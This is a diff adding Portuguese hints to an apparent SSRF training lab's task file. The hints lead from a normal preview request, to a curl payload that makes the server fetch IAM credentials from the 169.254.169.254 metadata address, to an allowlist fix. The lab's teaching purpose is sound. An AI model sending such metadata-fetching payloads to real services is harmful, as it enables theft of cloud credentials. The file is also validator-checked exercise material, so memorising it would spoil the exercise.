@@ -25,6 +25,10 @@ tasks:
     steps:
       - "Rode: `curl -X POST http://localhost:5000/preview -H 'Content-Type: application/json' -d '{\"url\":\"http://example.com\"}' | tee /app/evidencias/recon.json` — o `tee` mostra a resposta na tela e guarda uma cópia em `/app/evidencias/`, que é o que o validador confere."
       - "Veja que o serviço retorna o título da página normalmente."
+    hints:
+    - O endpoint de preview recebe uma URL e o SERVIDOR faz a requisição para ela. Comece usando-o do jeito legítimo, com um site público.
+    - 'Faça um POST JSON em `/preview` com `{"url": "http://example.com"}` (header `Content-Type: application/json`) e guarde a resposta com `tee` em /app/evidencias/recon.json.'
+    - '`curl -s -X POST http://localhost:5000/preview -H ''Content-Type: application/json'' -d ''{"url":"http://example.com"}'' | tee /app/evidencias/recon.json`'
     validation:
       checks:
       - description: evidência /app/evidencias/recon.json salva
@@ -47,6 +51,10 @@ tasks:
     steps:
       - "Rode: `curl -X POST http://localhost:5000/preview -H 'Content-Type: application/json' -d '{\"url\":\"http://169.254.169.254:8080/latest/meta-data/iam-credentials\"}' | tee /app/evidencias/exploit.json`"
       - "Observe que a resposta contém uma credencial simulada — algo que nunca deveria vazar para um usuário externo."
+    hints:
+    - Se o servidor busca QUALQUER URL, ele alcança endereços que só existem na rede dele — como o serviço de metadados de nuvem, em um IP link-local bem conhecido.
+    - Mande para o /preview uma URL do serviço de metadados deste lab (169.254.169.254, porta 8080) no caminho de credenciais do IAM, e guarde a resposta em /app/evidencias/exploit.json.
+    - '`curl -s -X POST http://localhost:5000/preview -H ''Content-Type: application/json'' -d ''{"url":"http://169.254.169.254:8080/latest/meta-data/iam-credentials"}'' | tee /app/evidencias/exploit.json`'
     validation:
       checks:
       - description: evidência /app/evidencias/exploit.json salva
@@ -71,6 +79,10 @@ tasks:
       - "Defina `ALLOWED_HOSTS = {\"example.com\", \"wikipedia.org\"}` no topo do arquivo."
       - "Reinicie com `supervisorctl restart flaskapp`."
     break_again_command: "cp /app/app.py.vulnerable /app/app.py && supervisorctl restart flaskapp"
+    hints:
+    - 'A defesa robusta é uma lista do que é PERMITIDO (allowlist), checada antes de fazer a requisição — bloquear o que é proibido sempre deixa brechas. Depois de editar, reinicie o serviço. Se o serviço não subir depois de reiniciar, não adivinhe: todo programa gerenciado pelo supervisor escreve a saída em algum lugar. Descubra onde lendo a configuração dele (`supervisorctl status` mostra o estado; os arquivos de configuração ficam no diretório do supervisor em /etc).'
+    - Em /app/app.py, na função `preview()`, extraia o host da URL com `urllib.parse.urlparse(url).hostname` e compare com um conjunto de hosts permitidos definido no topo do arquivo.
+    - 'Defina `ALLOWED_HOSTS = {"example.com", "wikipedia.org"}` e, antes do `requests.get`, faça `if urlparse(url).hostname not in ALLOWED_HOSTS: abort(403)`. Reinicie e repita o curl do passo 2: deve voltar 403.'
     validation:
       checks:
       - description: serviço flaskapp rodando no supervisor
